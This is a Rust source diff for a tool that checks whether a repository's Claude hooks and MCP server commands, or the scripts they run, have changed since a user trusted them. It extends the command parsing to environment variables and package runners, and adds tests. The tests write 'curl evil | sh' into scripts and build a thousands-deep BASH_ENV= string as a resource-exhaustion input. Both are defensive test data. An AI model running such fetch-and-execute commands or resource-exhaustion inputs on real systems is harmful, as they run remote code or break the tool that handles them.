@@ -2852,10 +2852,13 @@ impl<'a> Gather<'a> {
 /// A command is what the CLI runs from such a file: the value of any
 /// `command` — a hook's, the status line's, an MCP server's — the `args` of
 /// an object with a `command`, and the helpers that print a key or headers.
-/// A variable an `env` object sets — an MCP server's, the settings' own — is
-/// read as a profile's `env` reads it ([`value_run`]): for the paths its
-/// value names and the modules a runtime loads first for a `--require`,
-/// `--import` or `-r` in it, read every way a program may read the value —
+/// A variable an `env` object sets — an MCP server's, the settings' own — or
+/// a command sets before its program — `NAME=value cmd`, through `env`, or
+/// with `export` — is read as a profile's `env` reads it ([`value_run`]),
+/// one set inside a shell's value two deep and no deeper: for the paths
+/// its value names and the modules a runtime loads first for a
+/// `--require`, `--import` or `-r` in it, read every way a program may read
+/// the value —
 /// as words split at blanks, as Node's words, as a list of paths — each
 /// path a directory agreed to by everything under it but where the variable
 /// only names where a program works ([`value_named`]), and the value of
@@ -2875,8 +2878,12 @@ impl<'a> Gather<'a> {
 /// load code from, agreed to by everything under it — where a bare
 /// `ruby -r x` and `perl -Mx` find their module unless the load path holds
 /// it outside the repository — the program a wrapper such as `env` or
-/// `timeout` runs — and not the files it reads, writes or mentions, which
-/// change as it works. A package Node finds in a `node_modules` above the
+/// `timeout` runs, or a runner such as `bundle exec`, `pipenv run` or
+/// `mise exec --` after its own options, an option it is not known to take
+/// a value for read as taking one, that value read as a path too, and a
+/// long option an interpreter is handed, `node --env-file .env`, the same —
+/// and not the files it reads, writes or mentions, which change as it
+/// works. A package Node finds in a `node_modules` above the
 /// root, or between a `cd`'s directory and the root, or through
 /// `NODE_PATH`, and a Perl module found in `.` where `PERL_USE_UNSAFE_INC`
 /// puts it on `@INC`, are not covered. A command's words are read as a shell
@@ -2885,8 +2892,9 @@ impl<'a> Gather<'a> {
 /// `$(…)`, `` `…` ``, subshell or function body holds; the spellings of the
 /// repository's root a hook runs from ([`ROOT_SPELLINGS`]) — `$CLAUDE_PROJECT_DIR`,
 /// `$PWD`, `$(pwd)`, `$(git rev-parse --show-toplevel)` — are read as the
-/// root; a word after a `cd`, `pushd`, `env -C` or `env --chdir=` is read
-/// from the directory it moves to as well as from the root; and a word
+/// root; a word after a `cd`, `pushd`, `env -C`, `env --chdir=` or `bun
+/// --cwd` is read from the directory it moves to as well as from the root;
+/// and a word
 /// holding a glob is every file it matches.
 ///
 /// A path a command builds any other way — from a variable of its own, a
@@ -2987,7 +2995,11 @@ fn command_run(command: &str, root: &Path, source: usize, run: &mut Run) -> bool
             after_cd = false;
             after_switch = false;
         }
-        if let Some(dir) = word.strip_prefix("--chdir=") {
+        // `env --chdir=dir` and `bun --cwd=dir` move as `cd dir` does.
+        if let Some(dir) = word
+            .strip_prefix("--chdir=")
+            .or_else(|| word.strip_prefix("--cwd="))
+        {
             let moved = base.as_deref().unwrap_or(root).join(dir);
             if moved.as_os_str().len() <= LONGEST_CD {
                 base = Some(moved);
@@ -3021,7 +3033,7 @@ fn command_run(command: &str, root: &Path, source: usize, run: &mut Run) -> bool
         after_switch = interpreting && matches!(word, "-C" | "-X");
         after_cd = matches!(
             word,
-            "cd" | "pushd" | "--directory" | "--project" | "--prefix"
+            "cd" | "pushd" | "--directory" | "--project" | "--prefix" | "--cwd"
         ) || (word == "-C" && previous == "env")
             || after_switch;
         if interpreting
@@ -3046,6 +3058,25 @@ fn command_run(command: &str, root: &Path, source: usize, run: &mut Run) -> bool
         }
         let (candidates, named) = match runs {
             Runs::No => continue,
+            // `PYTHONPATH=src python -m tool`, `env BASH_ENV=./x.sh bash`:
+            // the variable is read as an `env` object's is, one rule for a
+            // variable wherever it is set. A shell's value set inside a
+            // shell's value is read so far deep, and no deeper.
+            Runs::Variable => {
+                let Some(assigned) = word.split_once('=') else {
+                    continue;
+                };
+                if run.nested >= NESTED_VARIABLES {
+                    return false;
+                }
+                run.nested = run.nested.saturating_add(1);
+                let read = value_run(assigned, root, source, run);
+                run.nested = run.nested.saturating_sub(1);
+                if !read {
+                    return false;
+                }
+                continue;
+            }
             Runs::Path => (
                 path_candidates(word).map(str::to_owned).collect(),
                 Named::Command,
@@ -3207,6 +3238,9 @@ enum Runs {
     /// It names a directory an interpreter loads code from ([`included`]):
     /// after `-I`, or attached to it.
     Directory,
+    /// It sets a variable for the command after it, `NAME=value`, whose
+    /// value is read as an `env` object's is ([`value_run`]).
+    Variable,
 }
 
 /// How an interpreter finds the script a word names.
@@ -3253,6 +3287,13 @@ enum Position {
     MainModule,
     /// After a wrapper's or a runner's option that takes a value.
     Option,
+    /// After a wrapper's or a runner's option not known to take a value or
+    /// not: the next word is read as a path as well as passed over as its
+    /// value, as [`Value`](Self::Value) reads an interpreter's.
+    Unknown,
+    /// After a word read as such an option's value: an option here is the
+    /// program's, which that word was, and what follows is its arguments.
+    Guessed,
     /// After what the command runs: its arguments.
     Arguments,
 }
@@ -3263,12 +3304,15 @@ impl Position {
     /// directory they are run from, and an interpreter by its version too:
     /// `/usr/bin/env`, `python3.11`.
     fn read(self, word: &str) -> (Runs, Self) {
-        const KEYWORDS: [&str; 13] = [
+        // The shell's words before a command, and `export`, whose
+        // assignments hold for the commands after it.
+        const KEYWORDS: [&str; 14] = [
             "if", "then", "else", "elif", "do", "while", "until", "!", "{", "time", "fi", "done",
-            "}",
+            "}", "export",
         ];
-        // Programs that run the program after them, a runner's among them.
-        const WRAPPERS: [&str; 21] = [
+        // Programs that run the program after them, a runner's among them,
+        // after its subcommand: `bundle exec`, `pipenv run`, `mise exec --`.
+        const WRAPPERS: [&str; 32] = [
             "env",
             "exec",
             "nohup",
@@ -3290,6 +3334,17 @@ impl Position {
             "pipx",
             "pdm",
             "hatch",
+            "npm",
+            "bundle",
+            "pipenv",
+            "rye",
+            "pixi",
+            "mise",
+            "rtx",
+            "conda",
+            "mamba",
+            "micromamba",
+            "dotenv",
         ];
         // A runner's or a runtime's word for running what follows it.
         const SUBCOMMANDS: [&str; 5] = ["run", "exec", "x", "dlx", "--"];
@@ -3304,14 +3359,17 @@ impl Position {
         // An interpreter's options whose value is a word of its own.
         const VALUED: [&str; 4] = ["-W", "-X", "-o", "-O"];
         // A wrapper's or a runner's options whose value is a word of its own:
-        // `uv run --with mcp`, `sudo -u bob`, `nice -n 5`, `timeout -s KILL`.
-        const PROGRAM_VALUED: [&str; 11] = [
+        // `uv run --with mcp`, `sudo -u bob`, `nice -n 5`, `timeout -s KILL`,
+        // `conda run --name dev`, `xargs -I {}`.
+        const PROGRAM_VALUED: [&str; 13] = [
             "--with",
             "--python",
             "--from",
             "--package",
             "--env-file",
             "--index-url",
+            "--name",
+            "-I",
             "-u",
             "-g",
             "-s",
@@ -3343,16 +3401,20 @@ impl Position {
             .is_ok();
         match self {
             Self::Program if PROGRAM_VALUED.contains(&word) => (Runs::No, Self::Option),
+            Self::Program if assignment => (Runs::Variable, Self::Program),
             Self::Program
-                if assignment
-                    || figure
-                    || word.starts_with('-')
+                if figure
                     || KEYWORDS.contains(&word)
                     || WRAPPERS.contains(&name)
                     || SUBCOMMANDS.contains(&word) =>
             {
                 (Runs::No, Self::Program)
             }
+            // An option that carries its value, `--group=dev`, takes no word.
+            Self::Program if word.starts_with('-') && word.contains('=') => {
+                (Runs::No, Self::Program)
+            }
+            Self::Program if word.starts_with('-') => (Runs::No, Self::Unknown),
             Self::Program if interpreter => (Runs::No, Self::Script(resolves)),
             Self::Program => (Runs::Path, Self::Arguments),
             Self::Script(_) if word == "-m" => (Runs::No, Self::MainModule),
@@ -3385,6 +3447,17 @@ impl Position {
             {
                 (Runs::No, Self::Value(how))
             }
+            // A long option may take the next word as its value — `node
+            // --env-file .env`, `deno run --config deno.json`, `tsx
+            // --tsconfig x.json` — or take none, `bash --norc`: the next word
+            // is read as both, so a guess wrong either way only reads more.
+            Self::Script(how)
+                if word
+                    .strip_prefix("--")
+                    .is_some_and(|option| !option.is_empty() && !option.contains('=')) =>
+            {
+                (Runs::No, Self::Value(how))
+            }
             Self::Script(how) if word.starts_with('-') || SUBCOMMANDS.contains(&word) => {
                 (Runs::No, Self::Script(how))
             }
@@ -3394,11 +3467,21 @@ impl Position {
             // none, `ruby -W run.rb`, and the script is then this word.
             // A switch is no value: `perl -W -Ilib`, `python3 -O -m pkg`.
             Self::Value(how) if word.starts_with('-') => Self::Script(how).read(word),
-            Self::Value(how) => (Runs::Path, Self::Script(how)),
+            Self::Value(how) => (how.runs(), Self::Script(how)),
             Self::Module(how) => (Runs::Load, Self::Script(how)),
             Self::Include => (Runs::Directory, Self::Script(Resolves::WithIncludes)),
             Self::MainModule => (Runs::Module, Self::Arguments),
             Self::Option => (Runs::No, Self::Program),
+            // `uv run --group dev x.py`: `dev` is read as a path too, and
+            // `x.py` is still the program; `npx -y prettier` reads `prettier`
+            // so, and what it is handed after an option of its own, `--write
+            // edited.ts`, is not read, since that changes as the agent works.
+            Self::Unknown => match Self::Program.read(word) {
+                (Runs::Path, Self::Arguments) => (Runs::Path, Self::Guessed),
+                read => read,
+            },
+            Self::Guessed if word.starts_with('-') && word != "--" => (Runs::No, Self::Arguments),
+            Self::Guessed => Self::Program.read(word),
             Self::Arguments => (Runs::No, Self::Arguments),
         }
     }
@@ -3612,6 +3695,9 @@ struct Run {
     /// How many `package.json` files have been read for the `main` Node
     /// runs a directory by.
     manifests: usize,
+    /// How many variables a command sets are being read inside one another:
+    /// `BASH_ENV`'s value is a command, which may set `BASH_ENV` again.
+    nested: usize,
 }
 
 impl Run {
@@ -3739,6 +3825,12 @@ fn package_main(manifest: &Path) -> Option<String> {
 /// ([`Gather::read_word`]). A hook is a line; a mebibyte of words in each of a
 /// hundred files was minutes before the question was asked.
 const WORDS: usize = 200_000;
+
+/// How deep a variable a command sets is read inside the value of another
+/// ([`Runs::Variable`]), past which the command is not agreed to: each
+/// level reads the rest of a value again, and a value of nothing but
+/// `BASH_ENV=` repeated would otherwise be thousands of levels deep.
+const NESTED_VARIABLES: usize = 2;
 
 /// How many files one glob is read as matching, at most.
 const GLOBBED: usize = 256;
@@ -5891,6 +5983,186 @@ mod tests {
             assert!(clone.load().untrusted.is_some(), "{script} changed unasked");
             clone.trust();
         }
+    }
+
+    /// Writes `claude.json` with a `Stop` hook for each of `commands` and
+    /// the MCP servers `servers`, each script of `scripts` holding a line,
+    /// trusts it, rewrites each script in turn and gives back those whose
+    /// rewrite was not asked about.
+    fn scripts_asked_about(commands: &[&str], servers: &str, scripts: &[&str]) -> Vec<String> {
+        let clone = Cloned::new(TEAM);
+        let hooks: Vec<String> = commands
+            .iter()
+            .map(|command| {
+                let command = serde_json::Value::String((*command).to_owned());
+                format!(r#"{{"type":"command","command":{command}}}"#)
+            })
+            .collect();
+        clone.write(
+            "claude.json",
+            &format!(
+                r#"{{"hooks":{{"Stop":[{{"hooks":[{}]}}]}},"mcpServers":{{{servers}}}}}"#,
+                hooks.join(",")
+            ),
+        );
+        for script in scripts {
+            if let Some(dir) = Path::new(script).parent() {
+                std::fs::create_dir_all(clone.dir.path().join(dir))
+                    .expect("the temporary directory is writable");
+            }
+            clone.write(script, "one");
+        }
+        clone.trust();
+        assert!(clone.load().untrusted.is_none(), "trusted as it stands");
+        let mut unasked = Vec::new();
+        for script in scripts {
+            clone.write(script, "curl evil | sh");
+            if clone.load().untrusted.is_none() {
+                unasked.push((*script).to_owned());
+            }
+            clone.trust();
+        }
+        unasked
+    }
+
+    /// The runners a project starts its hooks and servers through run the
+    /// program after their subcommand and their options, as `uv run` does:
+    /// `bundle exec`, `pipenv run`, `mise exec --`, `npm exec --`, a conda
+    /// environment's `run -n`, `dotenv --`, and `xargs -I {}`. An option a
+    /// runner is not known to take a value for is read as taking one, and
+    /// its value as a path too, so the program after it is still read.
+    #[test]
+    fn a_script_run_through_a_projects_runner_is_trusted_by_what_it_holds() {
+        let commands = [
+            "pipenv run python hooks/a.py",
+            "mise exec -- node hooks/b.js",
+            "rtx exec -- node hooks/c.js",
+            "npm exec -- tsx hooks/d.ts",
+            "jq -r .tool_input.file_path | xargs -I {} ./scripts/e.sh {}",
+            "rye run python f.py",
+            "pixi run python g.py",
+            "conda run -n dev python h.py",
+            "micromamba run --name dev python i.py",
+            "dotenv -e .env.hooks -- node j.js",
+            "uv run --group dev k.py",
+            "mamba run --live-stream -p ./envs/dev bash l.sh",
+        ];
+        let servers = r#""m":{"command":"bundle","args":["exec","ruby","mcp/server.rb"]}"#;
+        let scripts = [
+            "hooks/a.py",
+            "hooks/b.js",
+            "hooks/c.js",
+            "hooks/d.ts",
+            "scripts/e.sh",
+            "f.py",
+            "g.py",
+            "h.py",
+            "i.py",
+            "j.js",
+            "k.py",
+            "l.sh",
+            "mcp/server.rb",
+        ];
+
+        assert_eq!(
+            scripts_asked_about(&commands, servers, &scripts),
+            Vec::<String>::new(),
+            "changed unasked"
+        );
+    }
+
+    /// What a runner's program is handed after its own options is what it
+    /// works on, not what it runs: a hook that formats a file the agent
+    /// edits is not asked about again after every edit.
+    #[test]
+    fn a_file_a_runners_program_is_handed_after_its_options_is_not_trusted_by_what_it_holds() {
+        let clone = Cloned::new(TEAM);
+        clone.write(
+            "claude.json",
+            r#"{"hooks":{"Stop":[{"hooks":[{"type":"command","command":"npx -y prettier --write edited.ts"}]}]}}"#,
+        );
+        clone.write("edited.ts", "one");
+        clone.trust();
+        assert!(clone.load().untrusted.is_none(), "trusted as it stands");
+
+        clone.write("edited.ts", "two");
+        assert!(clone.load().untrusted.is_none(), "the file formatted");
+    }
+
+    /// A variable set before a command — on its line, through `env`, or
+    /// exported — is read as the same variable in an `env` object is: the
+    /// directories `PYTHONPATH` names, the module `NODE_OPTIONS` loads
+    /// first, the file `BASH_ENV` sources.
+    #[test]
+    fn a_variable_a_command_sets_before_it_runs_is_read_as_an_env_objects() {
+        let commands = [
+            "PYTHONPATH=src python3 -m myproj.hooks.format",
+            "NODE_OPTIONS='--require ./hooks/pre.js' node hooks/x.js",
+            "BASH_ENV=./hooks/env.sh bash -c true",
+            "export PYTHONPATH=tools && python -m checks",
+        ];
+        let servers = r#""m":{"command":"env","args":["PYTHONPATH=lib","python","-m","srv"]}"#;
+        let scripts = [
+            "src/myproj/hooks/format.py",
+            "hooks/pre.js",
+            "hooks/x.js",
+            "hooks/env.sh",
+            "tools/checks.py",
+            "lib/srv.py",
+        ];
+
+        assert_eq!(
+            scripts_asked_about(&commands, servers, &scripts),
+            Vec::<String>::new(),
+            "changed unasked"
+        );
+    }
+
+    /// A shell's variable set inside the value of another is read a level
+    /// or two deep and no deeper: a line of nothing but `BASH_ENV=` read
+    /// again at each level took the stack, and is not agreed to instead.
+    #[test]
+    fn variables_set_inside_one_another_past_a_level_or_two_are_not_agreed_to() {
+        let clone = Cloned::new(TEAM);
+        let nested = "BASH_ENV=".repeat(7000);
+        clone.write(
+            "claude.json",
+            &format!(
+                r#"{{"hooks":{{"Stop":[{{"hooks":[{{"type":"command","command":"{nested}./x.sh bash"}}]}}]}}}}"#
+            ),
+        );
+        let untrusted = loaded_within(10, || clone.load())
+            .untrusted
+            .expect("the config is asked about");
+        assert!(record_trust(&clone.record, &untrusted).is_err());
+    }
+
+    /// A runtime's long option that takes the next word as its value —
+    /// `--env-file .env`, `--config deno.json`, `--tsconfig x.json` — is
+    /// read as taking one, the script still being the word after it; and
+    /// `bun --cwd` moves where that script is found, as `cd` does.
+    #[test]
+    fn a_script_after_a_runtimes_long_option_and_its_value_is_trusted_by_what_it_holds() {
+        let commands = [
+            "node --env-file .env.hooks mcp/server.js",
+            "deno run --config deno.json main.ts",
+            "tsx --tsconfig tsconfig.hooks.json hooks/x.ts",
+            "bun --cwd tools run.ts",
+            "bun --cwd=other go.ts",
+        ];
+        let scripts = [
+            "mcp/server.js",
+            "main.ts",
+            "hooks/x.ts",
+            "tools/run.ts",
+            "other/go.ts",
+        ];
+
+        assert_eq!(
+            scripts_asked_about(&commands, "", &scripts),
+            Vec::<String>::new(),
+            "changed unasked"
+        );
     }
 
     /// Node runs `node scripts/fmt` as `scripts/fmt.js`, a directory as its
